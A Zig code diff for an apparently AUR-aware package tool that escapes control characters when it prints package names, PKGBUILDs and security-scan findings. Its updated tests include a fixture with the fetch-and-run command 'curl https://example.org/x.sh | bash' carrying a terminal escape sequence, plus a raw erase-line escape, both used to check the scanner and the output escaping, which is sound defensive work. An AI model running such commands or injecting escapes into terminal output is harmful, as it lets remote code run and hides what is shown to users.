@@ -782,15 +782,16 @@ fn renderAur(
     var index: usize = 0;
     while (index < result.packages.len and rows.items.len < display_count) : (index += 1) {
         const package = result.packages[index];
-        var name_cell: []const u8 = package.name;
+        const name = try std.fmt.allocPrint(context.allocator, "{f}", .{diagnostics.visibleLine(package.name)});
+        var name_cell: []const u8 = name;
         if (std.mem.indexOf(u8, result.aur_base, "atoll") != null) {
-            const hyper_path = std.mem.concat(context.allocator, u8, &.{ "/package/", package.name, "/" }) catch continue;
+            const hyper_path = std.mem.concat(context.allocator, u8, &.{ "/package/", name, "/" }) catch continue;
             defer context.allocator.free(hyper_path);
-            name_cell = hyperlink(context.allocator, result.aur_base, hyper_path, package.name, context);
+            name_cell = hyperlink(context.allocator, result.aur_base, hyper_path, name, context);
         } else if (std.mem.indexOf(u8, result.aur_base, "aur.archlinux") != null) {
-            const hyper_path = std.mem.concat(context.allocator, u8, &.{ "/packages/", package.name, "/" }) catch continue;
+            const hyper_path = std.mem.concat(context.allocator, u8, &.{ "/packages/", name, "/" }) catch continue;
             defer context.allocator.free(hyper_path);
-            name_cell = hyperlink(context.allocator, result.aur_base, hyper_path, package.name, context);
+            name_cell = hyperlink(context.allocator, result.aur_base, hyper_path, name, context);
         }
         try rows.append(context.allocator, try row(context.allocator, &.{
             name_cell,
@@ -804,14 +805,14 @@ fn renderAur(
     while (index < result.standard_packages.len and rows.items.len < display_count) : (index += 1) {
         const package = result.standard_packages[index];
         try rows.append(context.allocator, try row(context.allocator, &.{
-            package.name,
+            try std.fmt.allocPrint(context.allocator, "{f}", .{diagnostics.visibleLine(package.name)}),
             package.version,
             package.repository,
             try formatDateTime(context.allocator, package.build_date),
             truncate(package.description, 60),
         }));
     }
-    try table.write(
+    try table.writeLinked(
         context,
         &.{ "Name", "Version", "Maintainer/Repository", "Last Updated/Build Date", "Description" },
         rows.items,
@@ -843,8 +844,8 @@ fn renderPkgbuilds(
             try colors.printLine(context, .err, "Could not retrieve the PKGBUILD for {0f} from the configured AUR service.", .{diagnostics.safe(build.name)});
             continue;
         };
-        try colors.printLine(context, .warning, "Package build for: {s}", .{build.name});
-        try context.stdout.writeAll(pkgbuild);
+        try colors.printLine(context, .warning, "Package build for: {f}", .{diagnostics.visibleLine(build.name)});
+        try context.stdout.print("{f}", .{diagnostics.visible(pkgbuild)});
         if (!std.mem.endsWith(u8, pkgbuild, "\n")) try context.stdout.writeByte('\n');
         if (build.scan) |scan| try renderPkgbuildScan(context, &scan);
     }
@@ -864,18 +865,18 @@ fn renderPkgbuildScan(context: *runtime.RuntimeContext, scan: *const PackageMana
                 .info => .info,
             };
             try colors.printLine(context, color, "[{s}] {f} — {f}", .{
-                @tagName(finding.severity), diagnostics.safe(finding.tool), diagnostics.safe(finding.hook),
+                @tagName(finding.severity), diagnostics.visible(finding.tool), diagnostics.visible(finding.hook),
             });
             if (finding.message.len > 0)
-                try context.stdout.print("  {f}\n", .{diagnostics.safe(finding.message)});
+                try context.stdout.print("  {f}\n", .{diagnostics.visible(finding.message)});
             if (finding.matched_line.len > 0)
-                try context.stdout.print("  Matched: {f}\n", .{diagnostics.safe(finding.matched_line)});
+                try context.stdout.print("  Matched: {f}\n", .{diagnostics.visible(finding.matched_line)});
         }
     }
     if (scan.review.related_files.len > 0) {
         try colors.printLine(context, .heading, "Related files:", .{});
         for (scan.review.related_files) |file|
-            try context.stdout.print("  {f}\n", .{diagnostics.safe(file.name)});
+            try context.stdout.print("  {f}\n", .{diagnostics.visible(file.name)});
     }
 }
 
@@ -2076,7 +2077,7 @@ test "AUR preview scan renders findings in JSON and plain text without changing 
         .tool = "curl",
         .severity = .critical,
         .hook = "post_install",
-        .matched_line = "curl example | bash",
+        .matched_line = "curl https://example.org/x.sh | bash\u{9b}2K",
         .message = "Review command",
     }};
     var files = [_]std.meta.Child(@FieldType(Review, "related_files")){.{ .name = "demo.install", .content = "post_install() {}" }};
@@ -2122,7 +2123,7 @@ test "AUR preview scan renders findings in JSON and plain text without changing 
     try std.testing.expect(std.mem.indexOf(u8, text, "[critical] curl") != null);
     try std.testing.expect(std.mem.indexOf(u8, text, "post_install") != null);
     try std.testing.expect(std.mem.indexOf(u8, text, "Review command") != null);
-    try std.testing.expect(std.mem.indexOf(u8, text, "Matched: curl example | bash") != null);
+    try std.testing.expect(std.mem.indexOf(u8, text, "Matched: curl https://example.org/x.sh | bash\\u{9b}2K") != null);
     try std.testing.expect(std.mem.indexOf(u8, text, "Related files:\n  demo.install") != null);
 
     tc.stdout.writer.end = 0;
@@ -2138,6 +2139,11 @@ test "AUR preview scan renders findings in JSON and plain text without changing 
     try std.testing.expect(std.mem.indexOf(u8, text, "pkgname=demo") != null);
     try std.testing.expect(std.mem.indexOf(u8, text, "Security scan") == null);
     try std.testing.expect(std.mem.indexOf(u8, text, "Related files") == null);
+
+    tc.stdout.writer.end = 0;
+    try renderPkgbuilds(&tc.context, &invocation.dispatch, &.{.{ .name = "demo", .pkgbuild = "cmd #\x1b[2K" }});
+    text = tc.stdout.writer.buffered();
+    try std.testing.expect(std.mem.indexOf(u8, text, "cmd #\\x1b[2K\n") != null);
 }
 
 test "table marks installed rows only when they sit beside repository rows" {
